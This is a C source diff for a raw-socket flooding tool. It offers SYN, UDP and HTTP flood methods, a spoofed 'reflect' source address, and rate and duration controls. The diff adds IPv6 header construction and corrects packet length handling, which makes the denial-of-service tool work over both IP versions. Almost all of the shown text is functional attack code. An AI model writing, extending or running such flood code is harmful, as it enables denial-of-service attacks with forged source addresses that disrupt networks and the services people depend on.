@@ -11,6 +11,7 @@
 #include <sys/socket.h>
 #include <getopt.h>
 #include <netinet/ip.h>
+#include <netinet/ip6.h>
 #include <netinet/udp.h>
 #include <time.h>
 
@@ -21,7 +22,7 @@ struct ip_storage {
         struct in_addr  v4;
         struct in6_addr v6;
     };
-};
+} typedef ip_storage;
 
 struct target_socket {
     socklen_t sock_len;
@@ -31,7 +32,8 @@ struct target_socket {
 
 enum method {
     SYN_FLOOD,
-    UDP_FLOOD
+    UDP_FLOOD,
+    HTTP_FLOOD,
 } typedef method;
 
 enum pacing {
@@ -41,12 +43,12 @@ enum pacing {
 
 
 struct options {
-    struct target_socket target;
+    target_socket target;
     method method;
     pacing pacing;
     unsigned long rate;
     unsigned long duration;
-    struct ip_storage reflect;
+    ip_storage reflect;
 } typedef options;
 
 
@@ -54,6 +56,20 @@ struct options {
 static options opts = {0};
 
 
+struct ip6_hdr build_ip6_header(uint16_t data_size) {
+    struct ip6_hdr ip6_header;
+    ip6_header.ip6_ctlun.ip6_un1.ip6_un1_flow = htonl(
+	(6 << (32-4))  | // version 
+        (0xB8 << (32-12)) | // traffic class
+        (0)); // flow label
+    ip6_header.ip6_ctlun.ip6_un1.ip6_un1_plen = htons(data_size);
+    ip6_header.ip6_ctlun.ip6_un1.ip6_un1_nxt = IPPROTO_UDP;
+    ip6_header.ip6_ctlun.ip6_un1.ip6_un1_hlim = 64;
+    ip6_header.ip6_dst = ((struct sockaddr_in6 *)&opts.target.sockaddr)->sin6_addr;
+    ip6_header.ip6_src = opts.reflect.v6;
+    return ip6_header;
+
+}
 
 struct ip build_ip_header(uint data_size) {
 // 0b10001100
@@ -62,7 +78,7 @@ struct ip build_ip_header(uint data_size) {
     ip_header.ip_v = 4; // latest version
     ip_header.ip_hl = 5; // min size for normal header
     ip_header.ip_tos = 0xB8; // low delay, high throughput, priority
-    ip_header.ip_len = htons(sizeof(struct ip) + sizeof(struct udphdr) + data_size); // ip + udp header length
+    ip_header.ip_len = htons(sizeof(struct ip) + data_size); // ip + udp header length
     ip_header.ip_id = 0; // let kernel fill in
     ip_header.ip_off = 0;
     ip_header.ip_ttl = 64;
@@ -118,7 +134,7 @@ void display_options() {
     printf("Rate: %lu\n", opts.rate);
     printf("Pacing: %s\n", opts.pacing == BURST ? "Burst" : "Spread");
     printf("Reflect IP: %s\n", opts.reflect.family == 0 ? "Not Enabled" : reflect);
-
+    printf("INTERFACE: %i\n", ((struct sockaddr_in6 *)&opts.target.sockaddr)->sin6_scope_id);
 
 }
 
@@ -284,12 +300,12 @@ int main(int argc, char **argv) {
     display_options();
 
     int raw_sock;
-    if ((raw_sock = socket(AF_INET, SOCK_RAW, IPPROTO_RAW)) < 0) {
+    if ((raw_sock = socket(opts.target.sockaddr.ss_family, SOCK_RAW, IPPROTO_RAW)) < 0) {
 	perror("socket");
 	exit(EXIT_FAILURE);
     };
 
-
+    int NET_LAYER_HDR_SIZE = opts.target.sockaddr.ss_family == AF_INET ? sizeof(struct ip) : sizeof(struct ip6_hdr);
     int BATCH_SIZE = opts.rate < 100 ? opts.rate : 100;
     long total_packets_sent = 0;
     double batch_interval_sec = (double)BATCH_SIZE / opts.rate;
@@ -298,7 +314,7 @@ int main(int argc, char **argv) {
 
     struct mmsghdr msgs[BATCH_SIZE];
     struct iovec iov[BATCH_SIZE];
-    uint8_t packets[BATCH_SIZE][sizeof(struct udphdr) + sizeof(struct ip) + 50];
+    uint8_t packets[BATCH_SIZE][sizeof(struct udphdr) + NET_LAYER_HDR_SIZE + 50];
 
     clock_gettime(CLOCK_MONOTONIC, &start);
     next = start;
@@ -318,16 +334,25 @@ int main(int argc, char **argv) {
 	memset(packets, 0, sizeof(packets));
 	for (int i = 0; i < BATCH_SIZE; i++) {
 
+
 	    int rand_data_size = rand_between(5, 50);
-	    struct ip ip_header = build_ip_header(rand_data_size);
 	    struct udphdr udp_header = build_udp_header(rand_data_size);
 
+	    if (opts.target.sockaddr.ss_family == AF_INET) {
+		// IPv4
+		struct ip ip_header = build_ip_header(rand_data_size + sizeof(struct udphdr));
+		memcpy(packets[i], &ip_header, NET_LAYER_HDR_SIZE);
+	    } else {
+		//must be IPv6
+		struct ip6_hdr ip6_header = build_ip6_header(rand_data_size + sizeof(struct udphdr));
+		memcpy(packets[i], &ip6_header, NET_LAYER_HDR_SIZE);
+	    }
 
-	    memcpy(packets[i], &ip_header, sizeof(struct ip));
-	    memcpy(packets[i] + sizeof(struct ip), &udp_header, sizeof(udp_header));
-	    fill_random_bytes(packets[i] + sizeof(struct ip) + sizeof(struct udphdr), rand_data_size);
+	    memcpy(packets[i] + NET_LAYER_HDR_SIZE, &udp_header, sizeof(udp_header));
+
+	    fill_random_bytes(packets[i] + NET_LAYER_HDR_SIZE + sizeof(struct udphdr), rand_data_size);
 	    iov[i].iov_base = packets[i];
-	    iov[i].iov_len = sizeof(struct ip) + sizeof(struct udphdr) + rand_data_size; 
+	    iov[i].iov_len = NET_LAYER_HDR_SIZE + sizeof(struct udphdr) + rand_data_size; 
 	    msgs[i].msg_hdr.msg_name = (struct sockaddr *)&opts.target.sockaddr;
 	    msgs[i].msg_hdr.msg_namelen = opts.target.sock_len;
 	    msgs[i].msg_hdr.msg_iov = &iov[i];      // pointer to buffer
